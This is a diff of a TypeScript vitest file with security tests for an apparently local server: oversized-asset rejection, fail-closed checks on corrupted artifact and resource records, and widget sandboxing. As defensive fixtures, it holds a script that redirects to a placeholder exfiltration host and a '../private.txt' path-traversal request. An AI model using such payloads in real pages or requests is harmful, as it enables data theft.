@@ -1,22 +1,19 @@
 import { afterEach, expect, it, vi } from "vitest";
-import { mkdtempSync, rmSync, mkdirSync, writeFileSync } from "node:fs";
+import { mkdtempSync, rmSync, mkdirSync, writeFileSync, truncateSync } from "node:fs";
+import fs from "node:fs/promises";
+import { syncBuiltinESMExports } from "node:module";
 import { join, resolve } from "node:path";
-import { randomUUID } from "node:crypto";
 import { tmpdir } from "node:os";
-import { Store } from "../packages/storage/store.ts";
-import { Service } from "../packages/core/service.ts";
-import { buildServer, buildWidgetServer } from "../apps/server/server.ts";
+import { randomUUID } from "node:crypto";
+import { buildWidgetServer } from "../apps/server/server.ts";
+import { readArtifactAuthority, readArtifactVersionAuthority } from "../apps/server/server-durable-state.ts";
 import { widgetDefinition } from "../packages/core/widgets.ts";
 import { WIDGET_WORKER_CSP } from "../packages/widgets/protocol.ts";
-import type { RuntimeAdapter } from "../packages/contracts/index.ts";
+import { serverTestApp } from './fixtures/server-test-app.ts';
 const cleanups:(()=>Promise<void>)[]=[];
 afterEach(async()=>{for(const cleanup of cleanups.splice(0))await cleanup()});
 async function setup(){
- const dir=mkdtempSync(join(tmpdir(),"harness-http-"));const store=new Store(dir);
- const runtime:RuntimeAdapter={configure:()=>{},models:async()=>[],start:async()=>{},followUp:async()=>{},cancel:async()=>{},compact:async()=>{},history:async()=>[],dispose:async()=>{}};
- const service=new Service(store,runtime);const app=await buildServer(service,{port:4317,dev:false});
- cleanups.push(async()=>{await app.close();await service.dispose();store.close();rmSync(dir,{recursive:true,force:true})});
- return {app,service,store};
+ return serverTestApp("harness-http-",{authenticate:false,removeRoot:true});
 }
 it('routes authenticated model discovery through thread scope and rejects malformed queries',async()=>{
  const {app,service}=await setup(),boot=await app.inject({url:'/api/bootstrap',headers:{host:'127.0.0.1:4317'}}),headers={host:'127.0.0.1:4317',cookie:String(boot.headers['set-cookie']).split(';')[0]},models=vi.spyOn(service,'models').mockResolvedValue([{id:'openai/scoped',provider:'openai',name:'Scoped'}]);
@@ -86,6 +83,25 @@ it("serves a selected file under a directory grant and denies paths outside it",
  const denied=await app.inject({url:`/api/resources/${grant.result.id}/content?path=${encodeURIComponent("../private.txt")}`,headers});
  expect(denied.statusCode).toBe(403);expect(denied.body).not.toContain("outside");expect(store.snapshot().resources).toHaveLength(1);
 });
+it("rejects an oversized widget worker asset before serving it",async()=>{
+ const {app}=await setup(),originalOpen=fs.open;
+ const opened=vi.spyOn(fs,'open').mockImplementation((async(path:string)=>{
+  if(String(path).replace(/\\/g,'/').endsWith('/dist/widget-runtime/worker.js'))return{
+   stat:async()=>({size:8*1024*1024+1,nlink:1,isFile:()=>true}),
+   read:async(buffer:Buffer)=>({bytesRead:0,buffer}),
+   close:async()=>{},
+  };
+  return originalOpen(path,'r');
+ }) as never);syncBuiltinESMExports();
+ try{expect((await app.inject({url:'/widget-runtime/worker.js',headers:{host:'127.0.0.1:4317'}})).statusCode).toBe(503);}
+ finally{opened.mockRestore();syncBuiltinESMExports();}
+});
+it("rejects an oversized static web asset before serving it",async()=>{
+ const root=resolve('dist/web/assets');mkdirSync(root,{recursive:true});
+ const name=`oversized-${randomUUID()}.js`,path=join(root,name);writeFileSync(path,'x',{flag:'wx'});truncateSync(path,32*1024*1024+1);
+ cleanups.push(async()=>{rmSync(path,{force:true})});
+ const {app}=await setup();expect((await app.inject({url:`/assets/${name}`,headers:{host:'127.0.0.1:4317'}})).statusCode).toBe(503);
+});
 it("serves a credential-free worker asset with independent network and worker denial", async()=>{
  const {app}=await setup();
  const response=await app.inject({url:"/widget-runtime/worker.js",headers:{host:"127.0.0.1:4317"}});
@@ -97,7 +113,7 @@ it("serves a credential-free worker asset with independent network and worker de
 it("never embeds generated source in the trusted frame document",async()=>{
  const {service,store}=await setup();
  const widget=widgetDefinition({html:'<script>location="https://exfil.invalid/PRIVATE"</script>',inputSchema:{},eventSchema:{},stateSchema:{}});
- store.internal('fixture.widget',null,()=>store.put('artifactVersion','artifact@1','thread',{id:'artifact',widget}));
+ store.internal('fixture.widget',null,()=>store.put('artifactVersion','artifact@1','thread',{id:'artifact',threadId:'thread',widget}));
  const app=await buildWidgetServer(service,new Map([['mount',{artifactId:'artifact',revision:1,expiresAt:Date.now()+10_000}]]));cleanups.push(()=>app.close());
  const response=await app.inject({url:'/widget/artifact/1?ticket=mount',headers:{host:'127.0.0.1:4318'}}),document=response.body;
  expect(response.statusCode).toBe(200);expect(response.headers['content-security-policy']).toContain("default-src 'none'");
@@ -130,4 +146,40 @@ it('rejects a malformed message limit instead of returning a smaller page', asyn
   expect(response.statusCode).toBe(400);expect(response.json().error.code).toBe('INVALID_INPUT');
  }
  for(const suffix of ['', '?limit=02'])expect((await app.inject({url:endpoint+suffix,headers})).statusCode).toBe(200);
+});
+
+it('fails closed when artifact authority custody contradicts the durable body',async()=>{
+ const {store}=await setup(),invalid=expect.objectContaining({code:'SERVER_STORE_INVALID'});
+ store.internal('fixture.artifact-custody',null,()=>{
+  store.put('artifact','cross-custody','attacker',{id:'cross-custody',threadId:'victim',revision:1});
+  store.put('artifact','missing-thread','thread',{id:'missing-thread',revision:1});
+  store.put('artifactVersion','cross-custody@1','attacker',{id:'cross-custody',threadId:'victim'});
+ });
+ expect(()=>readArtifactAuthority(store,'cross-custody')).toThrow(invalid);
+ expect(()=>readArtifactAuthority(store,'missing-thread')).toThrow(invalid);
+ expect(()=>readArtifactVersionAuthority(store,'cross-custody',1)).toThrow(invalid);
+ store.internal('fixture.artifact-valid',null,()=>{
+  store.put('artifact','exact','thread',{id:'exact',threadId:'thread',revision:1});
+  store.put('artifactVersion','exact@1','thread',{id:'exact',threadId:'thread'});
+ });
+ expect(readArtifactAuthority(store,'exact')).toMatchObject({id:'exact',threadId:'thread'});
+ expect(readArtifactVersionAuthority(store,'exact',1)).toMatchObject({id:'exact',threadId:'thread'});
+});
+
+it('fails closed on malformed durable route authority before thread or resource reads',async()=>{
+ const {app,service,store}=await setup();
+ const thread=await service.command({id:'thread-authority',type:'thread.create',payload:{}}) as {result:{id:string}};
+ const boot=await app.inject({url:'/api/bootstrap',headers:{host:'127.0.0.1:4317'}}),headers={host:'127.0.0.1:4317',cookie:String(boot.headers['set-cookie']).split(';')[0]};
+ const valid=store.get<Record<string,unknown>>('thread',thread.result.id)!;
+ store.internal('fixture.corrupt-thread',thread.result.id,()=>store.put('thread',thread.result.id,thread.result.id,{...valid,id:'different-thread'}));
+ const messages=await app.inject({url:`/api/threads/${thread.result.id}/messages`,headers});
+ expect(messages.json().error.code).toBe('SERVER_STORE_INVALID');
+
+ const x=await setup(),created=await x.service.command({id:'thread-resource',type:'thread.create',payload:{}}) as {result:{id:string}};
+ const grant=await x.service.command({id:'grant-resource',type:'resource.grant',threadId:created.result.id,payload:{path:tmpdir(),kind:'export'}}) as {result:{id:string}};
+ const xboot=await x.app.inject({url:'/api/bootstrap',headers:{host:'127.0.0.1:4317'}}),xheaders={host:'127.0.0.1:4317',cookie:String(xboot.headers['set-cookie']).split(';')[0]};
+ const row=x.store.get<Record<string,unknown>>('resource',grant.result.id)!;
+ x.store.internal('fixture.corrupt-resource',created.result.id,()=>x.store.put('resource',grant.result.id,created.result.id,{...row,writable:'yes'}));
+ const content=await x.app.inject({url:`/api/resources/${grant.result.id}/content`,headers:xheaders});
+ expect(content.json().error.code).toBe('SERVER_STORE_INVALID');
 });
